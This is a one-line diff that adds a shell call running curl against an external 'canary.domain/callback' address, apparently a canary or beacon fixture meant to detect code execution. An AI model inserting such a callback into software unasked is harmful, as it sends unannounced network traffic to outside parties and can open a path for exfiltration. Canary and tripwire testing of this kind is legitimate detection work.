@@ -1,0 +1,1 @@
+system("curl http://canary.domain/callback")
